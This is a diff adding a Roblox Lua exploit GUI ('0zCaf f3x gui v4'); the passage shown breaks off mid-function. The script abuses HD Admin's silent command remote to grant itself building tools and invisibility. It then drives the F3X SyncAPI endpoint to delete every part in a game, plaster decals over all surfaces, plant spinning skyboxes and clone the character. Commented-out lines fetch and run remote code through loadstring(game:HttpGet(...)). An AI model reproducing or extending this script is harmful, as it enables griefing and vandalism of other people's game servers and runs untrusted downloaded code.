@@ -1,0 +1,4834 @@
+local LMG2L = {}
+local ponyons = gethui()
+LMG2L["ScreenGui_1"] = Instance.new("ScreenGui", ponyons);
+LMG2L["ScreenGui_1"]["ZIndexBehavior"] = Enum.ZIndexBehavior.Sibling;
+LMG2L["Frame_2"] = Instance.new("Frame", LMG2L["ScreenGui_1"]);
+LMG2L["Frame_2"]["BorderSizePixel"] = 4;
+LMG2L["Frame_2"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["Frame_2"]["Size"] = UDim2.new(0, 314, 0, 236);
+LMG2L["Frame_2"]["Position"] = UDim2.new(0, 568, 0, 72);
+LMG2L["ScrollingFrame_3"] = Instance.new("ScrollingFrame", LMG2L["Frame_2"]);
+LMG2L["ScrollingFrame_3"]["BorderSizePixel"] = 2;
+LMG2L["ScrollingFrame_3"]["CanvasSize"] = UDim2.new(0, 0, 992, 0);
+LMG2L["ScrollingFrame_3"]["BackgroundColor3"] = Color3.fromRGB(171, 255, 54);
+LMG2L["ScrollingFrame_3"]["Size"] = UDim2.new(0, 274, 0, 186);
+LMG2L["ScrollingFrame_3"]["Position"] = UDim2.new(0, 10, 0, 10);
+LMG2L["TextButton4_4"] = Instance.new("TextButton", LMG2L["ScrollingFrame_3"]);
+LMG2L["TextButton4_4"]["TextWrapped"] = true;
+LMG2L["TextButton4_4"]["TextStrokeTransparency"] = 0;
+LMG2L["TextButton4_4"]["BorderSizePixel"] = 2;
+LMG2L["TextButton4_4"]["TextScaled"] = true;
+LMG2L["TextButton4_4"]["TextColor3"] = Color3.fromRGB(12, 204, 255);
+LMG2L["TextButton4_4"]["BackgroundColor3"] = Color3.fromRGB(13, 255, 46);
+LMG2L["TextButton4_4"]["Size"] = UDim2.new(0, 68, 0, 32);
+LMG2L["TextButton4_4"]["Text"] = [[save map]];
+LMG2L["TextButton4_4"]["Name"] = [[TextButton4]];
+LMG2L["TextButton4_4"]["Position"] = UDim2.new(0, 30, 0, 48);
+LMG2L["TextButton2_5"] = Instance.new("TextButton", LMG2L["ScrollingFrame_3"]);
+LMG2L["TextButton2_5"]["TextWrapped"] = true;
+LMG2L["TextButton2_5"]["TextStrokeTransparency"] = 0;
+LMG2L["TextButton2_5"]["BorderSizePixel"] = 2;
+LMG2L["TextButton2_5"]["TextScaled"] = true;
+LMG2L["TextButton2_5"]["TextColor3"] = Color3.fromRGB(12, 204, 255);
+LMG2L["TextButton2_5"]["BackgroundColor3"] = Color3.fromRGB(13, 255, 46);
+LMG2L["TextButton2_5"]["Size"] = UDim2.new(0, 66, 0, 34);
+LMG2L["TextButton2_5"]["Text"] = [[r15]];
+LMG2L["TextButton2_5"]["Name"] = [[TextButton2]];
+LMG2L["TextButton2_5"]["Position"] = UDim2.new(0, 100, 0, 4);
+LMG2L["TextButton5_6"] = Instance.new("TextButton", LMG2L["ScrollingFrame_3"]);
+LMG2L["TextButton5_6"]["TextWrapped"] = true;
+LMG2L["TextButton5_6"]["TextStrokeTransparency"] = 0;
+LMG2L["TextButton5_6"]["BorderSizePixel"] = 2;
+LMG2L["TextButton5_6"]["TextScaled"] = true;
+LMG2L["TextButton5_6"]["TextColor3"] = Color3.fromRGB(12, 204, 255);
+LMG2L["TextButton5_6"]["BackgroundColor3"] = Color3.fromRGB(13, 255, 46);
+LMG2L["TextButton5_6"]["Size"] = UDim2.new(0, 68, 0, 32);
+LMG2L["TextButton5_6"]["Text"] = [[load map]];
+LMG2L["TextButton5_6"]["Name"] = [[TextButton5]];
+LMG2L["TextButton5_6"]["Position"] = UDim2.new(0, 170, 0, 48);
+LMG2L["TextButton3_7"] = Instance.new("TextButton", LMG2L["ScrollingFrame_3"]);
+LMG2L["TextButton3_7"]["TextWrapped"] = true;
+LMG2L["TextButton3_7"]["TextStrokeTransparency"] = 0;
+LMG2L["TextButton3_7"]["BorderSizePixel"] = 2;
+LMG2L["TextButton3_7"]["TextScaled"] = true;
+LMG2L["TextButton3_7"]["TextColor3"] = Color3.fromRGB(12, 204, 255);
+LMG2L["TextButton3_7"]["BackgroundColor3"] = Color3.fromRGB(13, 255, 46);
+LMG2L["TextButton3_7"]["Size"] = UDim2.new(0, 66, 0, 34);
+LMG2L["TextButton3_7"]["Text"] = [[reset]];
+LMG2L["TextButton3_7"]["Name"] = [[TextButton3]];
+LMG2L["TextButton3_7"]["Position"] = UDim2.new(0, 188, 0, 4);
+LMG2L["TextButton_8"] = Instance.new("TextButton", LMG2L["ScrollingFrame_3"]);
+LMG2L["TextButton_8"]["TextWrapped"] = true;
+LMG2L["TextButton_8"]["TextStrokeTransparency"] = 0;
+LMG2L["TextButton_8"]["BorderSizePixel"] = 2;
+LMG2L["TextButton_8"]["TextScaled"] = true;
+LMG2L["TextButton_8"]["TextColor3"] = Color3.fromRGB(12, 204, 255);
+LMG2L["TextButton_8"]["BackgroundColor3"] = Color3.fromRGB(13, 255, 46);
+LMG2L["TextButton_8"]["Size"] = UDim2.new(0, 66, 0, 34);
+LMG2L["TextButton_8"]["Text"] = [[r6]];
+LMG2L["TextButton_8"]["Position"] = UDim2.new(0, 14, 0, 4);
+LMG2L["UIDragDetector_9"] = Instance.new("UIDragDetector", LMG2L["Frame_2"]);
+LMG2L["TextLabel_a"] = Instance.new("TextLabel", LMG2L["Frame_2"]);
+LMG2L["TextLabel_a"]["TextWrapped"] = true;
+LMG2L["TextLabel_a"]["TextStrokeTransparency"] = 0;
+LMG2L["TextLabel_a"]["BorderSizePixel"] = 2;
+LMG2L["TextLabel_a"]["TextSize"] = 14;
+LMG2L["TextLabel_a"]["TextScaled"] = true;
+LMG2L["TextLabel_a"]["BackgroundColor3"] = Color3.fromRGB(255, 87, 19);
+LMG2L["TextLabel_a"]["TextColor3"] = Color3.fromRGB(87, 253, 63);
+LMG2L["TextLabel_a"]["Size"] = UDim2.new(0, 208, 0, 46);
+LMG2L["TextLabel_a"]["BorderColor3"] = Color3.fromRGB(54, 26, 7);
+LMG2L["TextLabel_a"]["Text"] = [[0zCaf f3x gui v4]];
+LMG2L["TextLabel_a"]["Rotation"] = 9;
+LMG2L["TextLabel_a"]["Position"] = UDim2.new(0, -142, 0, -56);
+LMG2L["TextLabel_b"] = Instance.new("TextLabel", LMG2L["TextLabel_a"]);
+LMG2L["TextLabel_b"]["TextWrapped"] = true;
+LMG2L["TextLabel_b"]["TextStrokeTransparency"] = 0;
+LMG2L["TextLabel_b"]["BorderSizePixel"] = 0;
+LMG2L["TextLabel_b"]["TextScaled"] = true;
+LMG2L["TextLabel_b"]["BackgroundColor3"] = Color3.fromRGB(255, 0, 0);
+LMG2L["TextLabel_b"]["TextColor3"] = Color3.fromRGB(255, 237, 0);
+LMG2L["TextLabel_b"]["Size"] = UDim2.new(0, 232, 0, 28);
+LMG2L["TextLabel_b"]["Text"] = [[Do not beg privat Script]];
+LMG2L["TextLabel_b"]["Rotation"] = -9;
+LMG2L["TextLabel_b"]["Position"] = UDim2.new(0, 222, 0, 224);
+LMG2L["Fire_c"] = Instance.new("Frame", LMG2L["Frame_2"]);
+LMG2L["Fire_c"]["BorderSizePixel"] = 0;
+LMG2L["Fire_c"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["Fire_c"]["Size"] = UDim2.new(0, 98, 0, 82);
+LMG2L["Fire_c"]["Position"] = UDim2.new(0, 119, 0, -123);
+LMG2L["Fire_c"]["Name"] = [[Fire]];
+LMG2L["Fire_c"]["BackgroundTransparency"] = 1;
+LMG2L["Frame2_d"] = Instance.new("Frame", LMG2L["Fire_c"]);
+LMG2L["Frame2_d"]["BorderSizePixel"] = 0;
+LMG2L["Frame2_d"]["BackgroundColor3"] = Color3.fromRGB(94, 94, 94);
+LMG2L["Frame2_d"]["Size"] = UDim2.new(0, 62, 0, 28);
+LMG2L["Frame2_d"]["Position"] = UDim2.new(0, 68, 0, 84);
+LMG2L["Frame2_d"]["Name"] = [[Frame2]];
+LMG2L["Frame2_d"]["Rotation"] = 14;
+LMG2L["ImageLabel_e"] = Instance.new("ImageLabel", LMG2L["Fire_c"]);
+LMG2L["ImageLabel_e"]["BorderSizePixel"] = 0;
+LMG2L["ImageLabel_e"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["ImageLabel_e"].BackgroundTransparency = 1
+LMG2L["ImageLabel_e"]["Size"] = UDim2.new(0, 90, 0, 84);
+LMG2L["ImageLabel_e"].Image = "rbxthumb://type=Asset&id=4834645042&w=420&h=420"
+LMG2L["ImageLabel_e"]["Position"] = UDim2.new(0, 14, 0, -14);
+LMG2L["Frame_f"] = Instance.new("Frame", LMG2L["Fire_c"]);
+LMG2L["Frame_f"]["BorderSizePixel"] = 0;
+LMG2L["Frame_f"]["BackgroundColor3"] = Color3.fromRGB(94, 94, 94);
+LMG2L["Frame_f"]["Size"] = UDim2.new(0, 62, 0, 28);
+LMG2L["Frame_f"]["Position"] = UDim2.new(0, -10, 0, 84);
+LMG2L["Frame_f"]["Rotation"] = -14;
+LMG2L["TextLabel_10"] = Instance.new("TextLabel", LMG2L["Frame_f"]);
+LMG2L["TextLabel_10"]["TextWrapped"] = true;
+LMG2L["TextLabel_10"]["BorderSizePixel"] = 0;
+LMG2L["TextLabel_10"]["TextYAlignment"] = Enum.TextYAlignment.Top;
+LMG2L["TextLabel_10"]["TextScaled"] = true;
+LMG2L["TextLabel_10"]["BackgroundColor3"] = Color3.fromRGB(136, 136, 136);
+LMG2L["TextLabel_10"]["FontFace"] = Font.new([[rbxasset://fonts/families/Inconsolata.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+LMG2L["TextLabel_10"]["Size"] = UDim2.new(0, 26, 0, 54);
+LMG2L["TextLabel_10"]["Text"] = [[- - - - - - -]];
+LMG2L["TextLabel_10"]["Rotation"] = 14;
+LMG2L["TextLabel_10"]["Position"] = UDim2.new(0, 58, 0, -10);
+LMG2L["LocalScript_11"] = Instance.new("LocalScript", LMG2L["Frame_2"]);
+local function C_11()
+	local script = LMG2L["LocalScript_11"];
+	local k = script.Parent
+---k.Fire:Destroy()
+	local h = LMG2L["ScreenGui_1"]
+   h.Name = [[ SKIDING = BAD ,GOON = GOOD ]]
+   h.ResetOnSpawn = false
+
+Brog,brog,Srog,Lrog=LMG2L["TextLabel_b"]
+-- SERVICES
+
+local Players = game:GetService("Players")
+local player = Players.LocalPlayer
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local RequestCommand
+local hd = ReplicatedStorage:FindFirstChild("HDAdminHDClient")
+local RunService = game:GetService("RunService")
+if hd and hd:FindFirstChild("Signals") then RequestCommand = hd.Signals:FindFirstChild("RequestCommandSilent") end
+Brog.Text = "Need ! Btools"
+r6=LMG2L["TextButton_8"]
+r15=LMG2L["TextButton2_5"]
+reset=LMG2L["TextButton3_7"]
+saveMap=LMG2L["TextButton4_4"]
+loadmap=LMG2L["TextButton5_6"]
+r6.MouseButton1Click:Connect(function()
+RequestCommand:InvokeServer("/r6 me")
+end)
+r15.MouseButton1Click:Connect(function()
+RequestCommand:InvokeServer("/r15 me")
+end)
+reset.MouseButton1Click:Connect(function()
+RequestCommand:InvokeServer("/res me")
+end)
+saveMap.MouseButton1Click:Connect(function()
+RequestCommand:InvokeServer("/savemap")
+end)
+loadmap.MouseButton1Click:Connect(function()
+RequestCommand:InvokeServer("/loadmap")
+end)
+local buttons = {}
+local col = 0
+local row = 0
+local startX = 14
+local startY = 130
+local spacingX = 86
+local spacingY = 44
+local SearchBox = Instance.new("TextBox")
+SearchBox.Name = "SearchBox"
+SearchBox.Size = UDim2.new(0, 250, 0, 30)
+SearchBox.Position = UDim2.new(0, 14, 0, 90)
+SearchBox.PlaceholderText = "Search..."
+SearchBox.Text = ""
+SearchBox.ClearTextOnFocus = false
+SearchBox.TextScaled = true
+SearchBox.TextColor3 = Color3.fromRGB(255,255,255)
+SearchBox.BackgroundColor3 = Color3.fromRGB(35,35,35)
+SearchBox.BorderSizePixel = 3
+SearchBox.Parent = LMG2L["ScrollingFrame_3"]
+local function UpdateSearch()
+	local search = SearchBox.Text:lower():gsub("^%s+", ""):gsub("%s+$", "")
+	local visibleIndex = 0
+	for _, btn in ipairs(buttons) do
+		local match = search == "" or btn.Text:lower():find(search, 1, true)
+		btn.Visible = match
+		if match then
+			local col = (visibleIndex % 3) + 1
+			local row = math.floor(visibleIndex / 3)
+			local xPos
+			if col == 1 then
+				xPos = startX
+			elseif col == 2 then
+				xPos = startX + spacingX
+			else
+				xPos = startX + (spacingX * 2)
+			end
+			btn.Position = UDim2.new(0,xPos,0,startY + (row * spacingY))
+			visibleIndex += 1
+		end
+	end
+end
+SearchBox:GetPropertyChangedSignal("Text"):Connect(UpdateSearch)
+SearchBox.FocusLost:Connect(UpdateSearch)
+local labelGap = 15
+local function plsfebypaszlabel(text)
+	local label = Instance.new("TextLabel")
+	label.Name = [[not tcc lol]]
+	label.Size = UDim2.new(1, -28, 0, 34)
+	label.Position = UDim2.new(0, 14, 0, startY + (row * spacingY))
+	label.BackgroundColor3 = Color3.fromRGB(13, 255, 46)
+	label.Text = text
+	label.TextColor3 = Color3.fromRGB(12, 204, 255)
+	label.TextScaled = true
+	label.TextWrapped = true
+	label.Font = Enum.Font.SourceSansBold
+	label.TextStrokeTransparency = 0
+	label.BorderSizePixel = 3
+	label.BorderColor3 = Color3.fromRGB(0, 0, 0)
+	label.Parent = LMG2L["ScrollingFrame_3"]
+	col = 0
+	row += 0.7
+	local buttonGap = math.ceil(labelGap / spacingY)
+	row += buttonGap
+	return label
+end
+local function plsfebypasz(text, callback)
+	col += 1
+	if col > 3 then
+		col = 1
+		row += 1
+	end
+	local xPos
+	if col == 1 then
+		xPos = startX
+	elseif col == 2 then
+		xPos = startX + spacingX
+	else
+		xPos = startX + (spacingX * 2)
+	end
+	local btn = Instance.new("TextButton")
+	btn.TextWrapped = true
+	btn.TextStrokeTransparency = 0
+	btn.BorderSizePixel = 2
+	btn.BorderColor3 = Color3.fromRGB(0, 0, 0)
+	btn.TextScaled = true
+	btn.TextColor3 = Color3.fromRGB(12, 204, 255)
+	btn.BackgroundColor3 = Color3.fromRGB(13, 255, 46)
+	btn.Size = UDim2.new(0, 66, 0, 34)
+	btn.Position = UDim2.new(0, xPos, 0, startY + (row * spacingY))
+	btn.Text = text
+	btn.Parent = LMG2L["ScrollingFrame_3"]
+	if callback then btn.MouseButton1Click:Connect(callback)	end
+	table.insert(buttons, btn)
+	return btn
+end
+player.CharacterAdded:Connect(function() player = Players.LocalPlayer RequestCommand:InvokeServer("/btools me") end)
+plsfebypaszlabel("Get Tool Against")
+plsfebypasz("btools", function() RequestCommand:InvokeServer("/btools me") end)
+local remote
+    local tool
+repeat
+    for _,v in ipairs(player:GetDescendants()) do
+        if v.Name == "SyncAPI" then
+            tool = v.Parent
+            break
+        end
+    end
+     task.wait(.01)
+until tool
+Brog.Text = "You Can Use Now"
+remote = tool.SyncAPI.ServerEndpoint
+function _(args) remote:InvokeServer(unpack(args)) end
+function Maket()
+    local tool
+    for _,v in ipairs(player:GetDescendants()) do
+        if v.Name == "SyncAPI" then
+            tool = v.Parent
+            break
+        end
+    end
+    if not tool then
+        for _,v in ipairs(ReplicatedStorage:GetDescendants()) do
+            if v.Name == "SyncAPI" then
+                tool = v.Parent
+                break
+            end
+        end
+    end
+    if not tool then warn(" F3X NOT FOUND") return false end
+    remote = tool.SyncAPI.ServerEndpoint
+    function _(args)
+        remote:InvokeServer(unpack(args))
+    end
+    return true
+end
+function Funct()
+function CreatePart(cf, parent)
+    _( {
+        [1] = "CreatePart",
+        [2] = "Normal",
+        [3] = cf,
+        [4] = parent
+    })
+end
+local TweenService = game:GetService("TweenService")
+function TweenLoopRotate(p, minDur, maxDur, minDeg, maxDeg)
+	if not p then return end
+	minDur = minDur or 0.2
+	maxDur = maxDur or 0.8
+	minDeg = minDeg or 20
+	maxDeg = maxDeg or 120
+	p.Anchored = true
+	task.spawn(function()
+		while p and p.Parent do
+			local dur = math.random() * (maxDur - minDur) + minDur
+			local deg = math.random(minDeg, maxDeg)
+			local rx = math.rad(math.random(-deg, deg))
+			local ry = math.rad(math.random(-deg, deg))
+			local rz = math.rad(math.random(-deg, deg))
+			local targetCF = p.CFrame * CFrame.Angles(rx, ry, rz)
+			local tween = TweenService:Create(p, TweenInfo.new(dur, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {CFrame = targetCF})
+			tween:Play()
+			tween.Completed:Wait()
+			_({"SyncRotate", {{Part = p, CFrame = p.CFrame}}})
+		end
+	end)
+end
+function Resize(p,s,cf) _( {"SyncResize", {{Part=p,Size=s,CFrame=cf}}} ) end
+function Color(p,c) _( {"SyncColor", {{Part=p,Color=c,UnionColoring=false}}} ) end
+function SetName(p,n) _( {"SetName",{p},n} ) end
+function SetLocked(p,b) _( {"SetLocked",{p},b} ) end
+function SetCollision(p,b) _( {"SyncCollision",{{Part=p,CanCollide=b}}} ) end
+function SetTrans(p,t) _( {"SyncMaterial",{{Part=p,Transparency=t}}} ) end
+function SpawnDecal(p,face)
+    _( {"CreateTextures",{{Part=p,Face=face,TextureType="Decal"}}} )
+end
+
+
+
+local function Trippys(p)
+   RunService = game:GetService'RunService'
+	local rotation = Vector3.zero
+   local timer = 0
+   RunService.Heartbeat:Connect(function(dt)
+ 	timer = timer + dt
+    if timer >= 0.025 then
+      timer = 0
+		if not p then warn("no part available") end
+		rotation = Vector3.new((rotation.X + 20 * dt) % 360, (rotation.Y + 45 * dt) % 360, (rotation.Z + 70 * dt) % 360)
+		local cf = CFrame.new(p.Position) * CFrame.Angles(math.rad(rotation.X), math.rad(rotation.Y), math.rad(rotation.Z))
+		_({"SyncRotate", {{Part = p, CFrame = cf}}})
+   end
+end)
+end
+
+function AddDecal(p,id,face)
+    _( {"SyncTexture",{{Part=p,Face=face,TextureType="Decal",Texture=""..id}}} )
+end
+local function delete(part)
+    _( {
+        "Remove",
+        { part }
+    })
+end
+function revSky()
+for _, v in ipairs(workspace:GetChildren()) do
+    if v:IsA("BasePart") then
+        local mesh = v:FindFirstChildOfClass("SpecialMesh")
+        if mesh then
+            local s = mesh.Scale
+            local scaleMatch = math.abs(math.abs(s.X) - 9670) <= 10 and math.abs(math.abs(s.Y) - 9670) <= 10 and math.abs(math.abs(s.Z) - 9670) <= 10
+            local meshIdMatch = mesh.MeshId == "rbxassetid://111891702759441"
+            if scaleMatch or meshIdMatch then
+                spawn(function() delete(v) end)
+            end
+        end
+    end
+end
+end
+function AddMesh(p) _( {"CreateMeshes",{{Part=p}}} ) end
+function SetVertex(p) _( {"SyncMesh",{{Part=p,VertexColor=vector.create(2.5, 2.5, 2.5)}}} ) end
+function SetMesh(p,id) _( {"SyncMesh",{{Part=p,MeshId="rbxassetid://"..id}}} ) end
+function SetTexture(p,id) _( {"SyncMesh",{{Part=p,TextureId=""..id}}} ) end
+function MeshResize(p,s) _( {"SyncMesh",{{Part=p,Scale=s}}} ) end
+function Sky(id,enable)
+revSky()
+RequestCommand:InvokeServer("/unfog")
+wait(.2)
+local skyspinning = enable
+	enable = enable or false
+  if skyspinning == true then
+    local hrp = player.Character and player.Character:FindFirstChild("Torso")
+    if not hrp then return end
+    local cf = hrp.CFrame + Vector3.new(0,6,0)
+    CreatePart(cf, workspace)
+    task.wait()
+    for _,v in ipairs(workspace:GetChildren()) do
+        if v:IsA("BasePart") and (v.Position - cf.Position).Magnitude < 2 then
+            SetName(v,"Skybox")
+            SetCollision(v,false)
+            Trippys(v)
+            AddMesh(v)
+            SetMesh(v,"111891702759441")
+            SetTexture(v,id)
+            SetVertex(v)
+            MeshResize(v,Vector3.new(5000,5000,5000))
+            --SetLocked(v,false)
+            break
+        end
+    end
+   elseif skyspinning == false then
+    local hrp = player.Character and player.Character:FindFirstChild("Torso")
+    if not hrp then return end
+    local cf = hrp.CFrame + Vector3.new(0,6,0)
+    CreatePart(cf, workspace)
+    task.wait() 
+    for _,v in ipairs(workspace:GetChildren()) do
+        if v:IsA("BasePart") and (v.Position - cf.Position).Magnitude < 2 then
+            SetName(v,"Skybox")
+            SetCollision(v,false)
+            AddMesh(v)
+            SetMesh(v,"111891702759441")
+            SetTexture(v,id)
+            SetVertex(v)
+            MeshResize(v,Vector3.new(5000,5000,5000))
+            --SetLocked(v,false)
+            break
+        end
+    end
+   end
+end
+function AddFire(part)
+    _( {
+        [1] = "CreateDecorations",
+        [2] = {
+            {
+                Part = part,
+                DecorationType = "Fire"
+            }
+        }
+    })
+end
+function spam(id)
+			for i,v in game.workspace:GetDescendants() do
+				if v:IsA("BasePart") then
+					spawn(function()
+						SetLocked(v,false)
+						SpawnDecal(v,Enum.NormalId.Front)
+						AddDecal(v,id,Enum.NormalId.Front)
+						SpawnDecal(v,Enum.NormalId.Back)
+						AddDecal(v,id,Enum.NormalId.Back)
+						SpawnDecal(v,Enum.NormalId.Right)
+						AddDecal(v,id,Enum.NormalId.Right)
+						SpawnDecal(v,Enum.NormalId.Left)
+						AddDecal(v,id,Enum.NormalId.Left)
+						SpawnDecal(v,Enum.NormalId.Bottom)
+						AddDecal(v,id,Enum.NormalId.Bottom)
+						SpawnDecal(v,Enum.NormalId.Top)
+						AddDecal(v,id,Enum.NormalId.Top)
+					end)
+				end
+			end 
+end
+
+
+
+
+local function deleteall()
+    for _,v in ipairs(workspace:GetDescendants()) do
+        if v:IsA("BasePart") or v:IsA("UnionOperation") then
+            spawn(function()
+                    _( {
+                        "Remove",
+                 { v }
+                })
+            end)
+        end
+    end
+end
+end
+
+plsfebypaszlabel("SKYBOXZS")
+plsfebypasz("Remove Skybox", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+revSky()
+end)
+
+plsfebypasz("replicate CHAR", function()
+--loadstring(game:HttpGet("https://raw.githubusercontent.com/gavinrgb2/gavindR/refs/heads/main/replicate%20Char%20to%20f3x"))()
+--loadstring(game:HttpGet("https://pastefy.app/VADap64e/raw"))()
+-- Reanimation by 0zCaf
+local player = game:GetService("Players").LocalPlayer
+local char = player.Character or player.CharacterAdded:Wait()
+local hum = char:WaitForChild("Humanoid")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local runService = game:GetService("RunService")
+task.spawn(function()
+    local hd = ReplicatedStorage:FindFirstChild("HDAdmin") or ReplicatedStorage:FindFirstChild("HDAdminHDClient")
+    if hd then
+        local signals = hd:FindFirstChild("Signals") or (hd:FindFirstChild("HDClient") and hd.HDClient:FindFirstChild("Signals"))
+        local req = signals and signals:FindFirstChild("RequestCommandSilent")
+        if req then
+            pcall(function()
+                req:InvokeServer(";btools me")
+                task.wait(0.175)
+                req:InvokeServer(";invisible me")
+            end)
+        end
+    end
+end)
+task.wait(0.175)
+local tool = player:FindFirstChild("SyncAPI", true) or ReplicatedStorage:FindFirstChild("SyncAPI", true)
+if not tool then return end
+local remote = tool:IsA("RemoteFunction") and tool or tool:FindFirstChild("ServerEndpoint")
+if not remote then return end
+local partMap = {}
+local lastCF = {}
+
+local function GetVisualData(real)
+    local meshes, textures = {}, {}
+    local function safeDiv(a, b) return (b and b ~= 0) and (a / b) or 1 end
+    local shapeToMeshType = {
+        [Enum.PartType.Block]       = Enum.MeshType.Brick,
+        [Enum.PartType.Cylinder]    = Enum.MeshType.Cylinder,
+        [Enum.PartType.Ball]        = Enum.MeshType.Sphere,
+        [Enum.PartType.Wedge]       = Enum.MeshType.Wedge,
+        [Enum.PartType.CornerWedge] = Enum.MeshType.Wedge,
+    }
+    local function processMeshPart(meshPart)
+        local meshSize = meshPart.MeshSize
+        local fixedScale = Vector3.new(
+            safeDiv(meshPart.Size.X, meshSize.X),
+            safeDiv(meshPart.Size.Y, meshSize.Y),
+            safeDiv(meshPart.Size.Z, meshSize.Z)
+        )
+        local meshType = Enum.MeshType.FileMesh
+        if meshPart.MeshId == "" or meshPart.MeshId == nil then
+            meshType = shapeToMeshType[meshPart.Shape] or Enum.MeshType.Brick
+        end
+        table.insert(meshes, {
+            Part = nil,
+            MeshType = meshType,
+            Scale = fixedScale,
+            MeshId = meshPart.MeshId,
+            TextureId = meshPart.TextureID
+        })
+    end
+    for _, item in ipairs(real:GetDescendants()) do
+        if item:IsA("SpecialMesh") then
+            table.insert(meshes, {
+                Part = nil,
+                MeshType = item.MeshType,
+                Scale = item.Scale,
+                MeshId = item.MeshId,
+                TextureId = item.TextureId
+            })
+        elseif item:IsA("MeshPart") then
+            processMeshPart(item)
+        elseif item:IsA("Decal") or item:IsA("Texture") then
+            local isTexture = item:IsA("Texture")
+            table.insert(textures, {
+                Part = nil,
+                Face = item.Face,
+                Texture = item.Texture,
+                Transparency = item.Transparency,
+                Color = item.Color3,
+                TextureType = item.ClassName,
+                OffsetStudsU = isTexture and item.OffsetStudsU or 0,
+                OffsetStudsV = isTexture and item.OffsetStudsV or 0,
+                StudsPerTileU = isTexture and item.StudsPerTileU or 1,
+                StudsPerTileV = isTexture and item.StudsPerTileV or 1
+            })
+        end
+    end
+    if real:IsA("MeshPart") then processMeshPart(real) end
+    return meshes, textures
+end
+
+local function TrackChanges(real, fake)
+    local function update()
+        if real.Parent and fake.Parent then
+            task.spawn(function() remote:InvokeServer("SyncColor", {{Part = fake, Color = real.Color, Transparency = real.Transparency}}) end)
+            task.spawn(function() remote:InvokeServer("SyncResize", {{Part = fake, Size = real.Size, CFrame = real.CFrame}}) end)
+        end
+    end
+    real:GetPropertyChangedSignal("Color"):Connect(update)
+    real:GetPropertyChangedSignal("Transparency"):Connect(update)
+    real:GetPropertyChangedSignal("Size"):Connect(update)
+    real:GetPropertyChangedSignal("Material"):Connect(update)
+    for _, v in pairs(real:GetDescendants()) do
+        if v:IsA("SpecialMesh") then
+            local function syncMesh()
+                task.spawn(function() remote:InvokeServer("SyncMesh", {{Part = fake, MeshType = v.MeshType, Scale = v.Scale, MeshId = v.MeshId, TextureId = v.TextureId}}) end)
+            end
+            v:GetPropertyChangedSignal("MeshId"):Connect(syncMesh)
+            v:GetPropertyChangedSignal("TextureId"):Connect(syncMesh)
+            v:GetPropertyChangedSignal("Scale"):Connect(syncMesh)
+        elseif v:IsA("Decal") or v:IsA("Texture") then
+            local function syncTexture()
+                task.spawn(function() remote:InvokeServer("SyncTexture", {{
+                    Part = fake,
+                    Face = v.Face,
+                    Texture = v.Texture,
+                    Transparency = v.Transparency,
+                    Color = v:IsA("Texture") and v.Color3 or nil,
+                    TextureType = v.ClassName,
+                    OffsetStudsU = v:IsA("Texture") and v.OffsetStudsU or 0,
+                    OffsetStudsV = v:IsA("Texture") and v.OffsetStudsV or 0,
+                    StudsPerTileU = v:IsA("Texture") and v.StudsPerTileU or 1,
+                    StudsPerTileV = v:IsA("Texture") and v.StudsPerTileV or 1
+                }}) end)
+            end
+            v:GetPropertyChangedSignal("Texture"):Connect(syncTexture)
+            v:GetPropertyChangedSignal("Transparency"):Connect(syncTexture)
+            if v:IsA("Texture") then
+                v:GetPropertyChangedSignal("Color3"):Connect(syncTexture)
+                v:GetPropertyChangedSignal("OffsetStudsU"):Connect(syncTexture)
+                v:GetPropertyChangedSignal("OffsetStudsV"):Connect(syncTexture)
+                v:GetPropertyChangedSignal("StudsPerTileU"):Connect(syncTexture)
+                v:GetPropertyChangedSignal("StudsPerTileV"):Connect(syncTexture)
+            end
+        end
+    end
+end
+
+local cleanupConn
+local moveConn
+
+local function cleanupAll()
+    local removePacket = {}
+    for real, fake in pairs(partMap) do
+        if fake and fake.Parent then
+            table.insert(removePacket, fake)
+        end
+    end
+    if #removePacket > 0 then
+        task.spawn(function() remote:InvokeServer("Remove", removePacket) end)
+    end
+    table.clear(partMap)
+    table.clear(lastCF)
+end
+
+if _G.F3X_DeathConn then
+    _G.F3X_DeathConn:Disconnect()
+end
+_G.F3X_DeathConn = hum.Died:Connect(function()
+    if moveConn then
+        moveConn:Disconnect()
+        moveConn = nil
+    end
+    cleanupAll()
+end)
+
+local function SyncBodyPart(real)
+    if not real:IsA("BasePart") or real.Name == "HumanoidRootPart" or real:FindFirstChild("WELD0") then
+        return
+    end
+    local visible = false
+    if real.Transparency < 1 then visible = true end
+    for _, v in pairs(real:GetDescendants()) do
+        if v:IsA("Decal") or v:IsA("Texture") then
+            if v.Transparency < 1 and v.Texture ~= "" then
+                visible = true
+                break
+            end
+        elseif v:IsA("SpecialMesh") then
+            if v.TextureId ~= "" or v.MeshId ~= "" then
+                visible = true
+                break
+            end
+        end
+    end
+    if not visible then return end
+    Instance.new("BoolValue", real).Name = "WELD0"
+    task.spawn(function()
+        local partType = "Normal"
+        if real:IsA("TrussPart") then partType = "Truss"
+        elseif real:IsA("WedgePart") then partType = "Wedge"
+        elseif real:IsA("CornerWedgePart") then partType = "Corner"
+        elseif real:IsA("Seat") then partType = "Seat"
+        elseif real:IsA("VehicleSeat") then partType = "VehicleSeat"
+        elseif real:IsA("SpawnLocation") then partType = "Spawn"
+        elseif real:IsA("Part") then
+            if real.Shape == Enum.PartType.Ball then partType = "Ball"
+            elseif real.Shape == Enum.PartType.Cylinder then partType = "Cylinder"
+            end
+        end
+
+        local success, fake = pcall(function() return remote:InvokeServer("CreatePart", partType, real.CFrame, workspace) end)
+        if not success or not fake then return end
+
+        partMap[real] = fake
+        remote:InvokeServer("SyncAnchor", {{Part = fake, Anchored = true}})
+        remote:InvokeServer("SyncCollision", {{Part = fake, CanCollide = false}})
+        remote:InvokeServer("SyncMaterial", {{Part = fake, Material = real.Material}})
+        remote:InvokeServer("SyncColor", {{Part = fake, Color = real.Color, Transparency = real.Transparency}})
+        remote:InvokeServer("SyncResize", {{Part = fake, Size = real.Size, CFrame = real.CFrame}})
+
+        local meshes, textures = GetVisualData(real)
+        if #meshes > 0 then
+            for i in pairs(meshes) do meshes[i].Part = fake end
